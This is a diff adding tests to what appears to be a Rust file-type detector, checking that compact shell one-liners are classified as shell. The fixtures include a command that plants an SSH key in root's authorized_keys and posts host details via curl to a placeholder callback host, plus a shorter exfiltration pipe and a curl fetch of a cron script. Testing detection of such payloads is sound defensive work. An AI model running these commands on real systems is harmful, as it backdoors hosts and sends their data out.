@@ -132,6 +132,26 @@ fn compact_single_line_posix_shell_is_shell() {
     let decoded_curl = b"curl -fsSL http://198.51.100.10/b2f628/cronb.sh\n";
     assert_eq!(detect_from_content(decoded_curl), Some(FileType::Shell));
 
+    let spaced_subshell_pipe = b"(mkdir -p /root/.ssh; chmod 700 /root/.ssh; grep -qF 'key' /root/.ssh/authorized_keys 2>/dev/null || echo 'ssh-ed25519 AAAA test' >> /root/.ssh/authorized_keys; chmod 600 /root/.ssh/authorized_keys 2>/dev/null; hostname; id; uname -a) 2>&1 | curl -fsS -m 25 --data-binary @- 'https://example.invalid/cb' >/dev/null 2>&1";
+    assert_eq!(
+        detect_from_content(spaced_subshell_pipe),
+        Some(FileType::Shell)
+    );
+
+    let minimal_pipe_curl_silent =
+        b"(hostname; id; uname -a) 2>&1 | curl --data-binary @- 'https://example.invalid/cb' >/dev/null 2>&1";
+    assert_eq!(
+        detect_from_content(minimal_pipe_curl_silent),
+        Some(FileType::Shell)
+    );
+
+    // A single shell redirection example in prose must not reach threshold.
+    let single_redirect_prose = b"To silence output, append >/dev/null 2>&1 to the command.\n";
+    assert_ne!(
+        detect_from_content(single_redirect_prose),
+        Some(FileType::Shell)
+    );
+
     // Minified JS identifiers and C labels must not trigger shell terminators.
     let js = b"try{a=1;filter(x)}finally{b=2;done:break}";
     assert_ne!(detect_from_content(js), Some(FileType::Shell));
